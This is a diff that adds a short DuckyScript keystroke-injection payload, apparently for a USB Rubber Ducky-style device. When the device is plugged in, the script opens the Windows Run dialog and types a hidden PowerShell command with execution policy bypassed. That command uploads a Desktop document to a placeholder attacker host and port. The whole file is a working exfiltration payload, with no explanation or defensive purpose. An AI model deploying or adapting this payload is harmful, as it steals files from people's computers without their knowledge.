@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$f=$env:USERPROFILE+'\Desktop\_payload_target.docx';$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$f)|Out-Null"
+ENTER
